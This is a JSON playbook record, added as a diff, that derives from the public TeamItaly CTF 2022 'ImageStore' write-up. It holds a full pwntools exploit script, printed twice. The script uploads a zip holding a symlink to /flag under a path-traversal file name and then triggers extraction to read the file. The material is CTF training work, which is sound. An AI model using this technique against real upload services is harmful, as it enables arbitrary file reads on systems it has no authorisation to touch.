@@ -1,0 +1,126 @@
+{
+  "id": "teamitaly-teamitalyctf-2022-62212d861256",
+  "technique_id": "TECH-7ED8CDF514AA488B",
+  "name": "TeamItaly CTF 2022",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "general",
+  "platform": "TeamItalyCTF 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "I keep too many photos of pizzas on my computer and my drive is almost full. Unfortunately I can't simply upload them to Google Photos because I don't like public cloud. So I decided to write my own CLI service to store all my images! Can you read /flag? This is a remote challenge, you can connect to the service with: nc imagestore.challs.teamitaly.eu 15000 Tip: to input a line longer than 4095 characters on your terminal, run stty -icanon; nc imagestore.challs.teamitaly.eu 15000.",
+  "concept": "I keep too many photos of pizzas on my computer and my drive is almost full. Unfortunately I can't simply upload them to Google Photos because I don't like public cloud. So I decided to write my own CLI service to store all my images! Can you read /flag? This is a remote challenge, you can connect to the service with: nc imagestore.challs.teamitaly.eu 15000 Tip: to input a line longer than 4095 characters on your terminal, run stty -icanon; nc imagestore.challs.teamitaly.eu 15000.",
+  "objective": "Reproduce the documented solution for TeamItaly CTF 2022 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "TeamItaly/TeamItalyCTF-2022",
+    "url": "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ImageStore/README.md",
+    "author": "TeamItaly",
+    "license": "not stated",
+    "path": "ImageStore/README.md",
+    "commit": "56f6d1c2a951132080269782c451692150518d44",
+    "retrieved_at": "2026-11-26T15:56:35.017642+00:00",
+    "content_sha256": "de9b101dfc33108092ade124655e4f1fdc8fdbb75523c4a217c01355eb861de0",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e1d2c9a5f693b7181fbed75d790a42514f5a28efd2bce089c38a36966acb020f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ImageStore/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ImageStore/README.md"
+  ],
+  "source_repository": "TeamItaly/TeamItalyCTF-2022",
+  "author": "TeamItaly",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:56:35.017675+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TeamItaly CTF 2022",
+      "general",
+      "TeamItalyCTF 2022"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\nimport subprocess\nfrom pwn import *\n\nJPEG_MAGIC_BYTES = b'\\xff\\xd8\\xff\\xdb'\n\nHOST = os.environ.get(\"HOST\", \"imagestore.challs.teamitaly.eu\")\nPORT = int(os.environ.get(\"PORT\", 15000))\n\nconn = remote(HOST, PORT)\n\nconn.recvuntil(b'> ')\nconn.send(b'1\\n') # upload an image\n\ninitial_path = os.getcwd()\nos.chdir('/tmp')\n\ntry:\n    os.remove('file.zip')\n    os.remove('flag')\nexcept:\n    pass\n\nsubprocess.run(['ln', '-s', '/flag', 'flag'])\nsubprocess.run(['zip', '--symlinks', 'file.zip', 'flag'])\n\nwith open('file.zip', 'rb') as zipfile:\n    content = zipfile.read()\n\nos.remove('file.zip')\nos.remove('flag')\n\nos.chdir(initial_path)\n\npayload = b64e(JPEG_MAGIC_BYTES + content).encode()\n\nconn.recvuntil(b': ') # image name\nconn.send(b'../../tmp/images.zip.zip\\n')\n\nconn.recvuntil(b': ') # image payload\nconn.send(payload + b'\\n')\n\nconn.recvuntil(b'> ')\nconn.send(b'4\\n') # upload multiple images\n\nconn.recvuntil(b': ') # zip payload\nconn.send(b'/\\n') # invalid base64\n\nconn.recvuntil(b'> ')\nconn.send(b'2\\n') # download an image\n\nconn.recvuntil(b'> ')\nconn.send(b'0\\n') # flag\nconn.recvuntil(b'\\n')\n\nflag = b64d(conn.recvuntil(b'\\n')).decode()\n\nconn.close()\n\n# Print the flag to stdout\nprint(flag)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\nimport subprocess\nfrom pwn import *\n\nJPEG_MAGIC_BYTES = b'\\xff\\xd8\\xff\\xdb'\n\nHOST = os.environ.get(\"HOST\", \"imagestore.challs.teamitaly.eu\")\nPORT = int(os.environ.get(\"PORT\", 15000))\n\nconn = remote(HOST, PORT)\n\nconn.recvuntil(b'> ')\nconn.send(b'1\\n') # upload an image\n\ninitial_path = os.getcwd()\nos.chdir('/tmp')\n\ntry:\n    os.remove('file.zip')\n    os.remove('flag')\nexcept:\n    pass\n\nsubprocess.run(['ln', '-s', '/flag', 'flag'])\nsubprocess.run(['zip', '--symlinks', 'file.zip', 'flag'])\n\nwith open('file.zip', 'rb') as zipfile:\n    content = zipfile.read()\n\nos.remove('file.zip')\nos.remove('flag')\n\nos.chdir(initial_path)\n\npayload = b64e(JPEG_MAGIC_BYTES + content).encode()\n\nconn.recvuntil(b': ') # image name\nconn.send(b'../../tmp/images.zip.zip\\n')\n\nconn.recvuntil(b': ') # image payload\nconn.send(payload + b'\\n')\n\nconn.recvuntil(b'> ')\nconn.send(b'4\\n') # upload multiple images\n\nconn.recvuntil(b': ') # zip payload\nconn.send(b'/\\n') # invalid base64\n\nconn.recvuntil(b'> ')\nconn.send(b'2\\n') # download an image\n\nconn.recvuntil(b'> ')\nconn.send(b'0\\n') # flag\nconn.recvuntil(b'\\n')\n\nflag = b64d(conn.recvuntil(b'\\n')).decode()\n\nconn.close()\n\n# Print the flag to stdout\nprint(flag)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:56:35.639248+00:00",
+  "updated_at": "2026-11-26T15:56:35.639262+00:00"
+}
